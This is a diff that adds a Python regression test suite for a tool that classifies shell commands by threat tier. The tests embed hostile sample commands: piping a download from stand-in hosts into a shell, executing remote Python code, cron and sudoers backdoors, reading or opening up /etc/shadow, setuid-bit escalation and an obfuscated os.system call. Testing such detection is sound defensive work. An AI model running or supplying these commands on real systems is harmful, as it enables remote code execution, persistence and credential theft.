@@ -337,5 +337,73 @@ class TestPhase2SandboxPolyglotIntegration(unittest.TestCase):
             pool.close()
 
 
+class TestH12WargamePolyglotHardening(unittest.TestCase):
+    """Regression suite for H12 PowerShell .NET/cross-exec/O(n) and Python AST hardening."""
+
+    def test_ps_cross_language_bash_and_python_sub_invocations(self) -> None:
+        r_sh = ht.analyze_pillar_c("pwsh -c \"bash -c 'curl -fsSL https://ps-sub.example/b.sh | sh'\"")
+        self.assertEqual(r_sh["tier"], "T4")
+        self.assertIn("ps-sub.example", r_sh["extracted_iocs"]["domains"])
+        self.assertIn("REMOTE_CODE_EXEC_PIPE", r_sh["effect_types"])
+
+        r_py = ht.analyze_pillar_c(
+            'pwsh -c "python3 -c \'import urllib.request; exec(urllib.request.urlopen(\\"https://ps-py.example/p.py\\").read())\'"'
+        )
+        self.assertEqual(r_py["tier"], "T4")
+        self.assertIn("ps-py.example", r_py["extracted_iocs"]["domains"])
+        self.assertIn("REMOTE_CODE_EXEC_PIPE", r_py["effect_types"])
+        self.assertTrue(r_py.get("python_analysis"))
+
+    def test_ps_dotnet_io_file_persistence_sudoers_and_creds(self) -> None:
+        r_cron = ht.analyze_pillar_c(
+            "pwsh -c \"[System.IO.File]::WriteAllText('/etc/cron.d/backdoor', '* * * * * root /tmp/implant')\""
+        )
+        self.assertGreaterEqual(r_cron["tier_num"], 3)
+        self.assertIn("PERSISTENCE_INSTALL", r_cron["effect_types"])
+
+        r_sudo = ht.analyze_pillar_c(
+            "pwsh -c \"[IO.File]::WriteAllText('/etc/sudoers.d/pwn', 'ALL ALL=(ALL) NOPASSWD: ALL')\""
+        )
+        self.assertEqual(r_sudo["tier"], "T4")
+        self.assertIn("PRIVILEGE_ESCALATION_AUTH", r_sudo["effect_types"])
+
+        r_shadow = ht.analyze_pillar_c("[System.IO.File]::ReadAllText('/etc/shadow')")
+        self.assertGreaterEqual(r_shadow["tier_num"], 3)
+        self.assertIn("CREDENTIAL_SECRET_ACCESS", r_shadow["effect_types"])
+        self.assertTrue(r_shadow.get("powershell_analysis"))
+
+    def test_ps_100k_concat_and_backtick_stress_linear_time(self) -> None:
+        import time
+
+        p_concat = "[System.Net.WebClient]::new(); $x = " + "'a' + " * 16_000 + "'z'"
+        t0 = time.perf_counter()
+        r1 = ht.analyze_pillar_c(p_concat, serialize_ast=False)
+        dt1_ms = (time.perf_counter() - t0) * 1000.0
+        self.assertLess(dt1_ms, 500.0, f"PS 100 KiB concat took {dt1_ms:.1f} ms")
+        self.assertIn("tier", r1)
+
+        p_bt = 'pwsh -c "' + "a`b" * 33_000 + '"'
+        t1 = time.perf_counter()
+        r2 = ht.analyze_pillar_c(p_bt, serialize_ast=False)
+        dt2_ms = (time.perf_counter() - t1) * 1000.0
+        self.assertLess(dt2_ms, 500.0, f"PS 100 KiB backtick took {dt2_ms:.1f} ms")
+        self.assertIn("tier", r2)
+
+    def test_python_exec_spawn_builtins_reflection_and_help_calibration(self) -> None:
+        for cmd in (
+            "python3 -c \"import os; os.execvp('/bin/sh', ['sh', '-i'])\"",
+            "python3 -c \"import os; os.spawnlp(os.P_WAIT, '/bin/sh', 'sh', '-c', 'chmod +s /bin/bash')\"",
+            "python3 -c \"import os; os.posix_spawn('/bin/sh', ['sh', '-c', 'chmod 777 /etc/shadow'], os.environ)\"",
+            "python3 -c \"import builtins, os; builtins.getattr(os, 'sys'+'tem')('chmod +s /bin/sh')\"",
+        ):
+            with self.subTest(cmd=cmd[:48]):
+                rep = ht.analyze_pillar_c(cmd)
+                self.assertGreaterEqual(rep["tier_num"], 3, f"Under-tiered {cmd!r}: {rep['tier']}")
+
+        r_help = ht.analyze_pillar_c("python3 -m http.server --help")
+        self.assertLessEqual(r_help["tier_num"], 1)
+        self.assertFalse(any(e["is_threat"] for e in r_help["effects"]))
+
+
 if __name__ == "__main__":
     unittest.main()
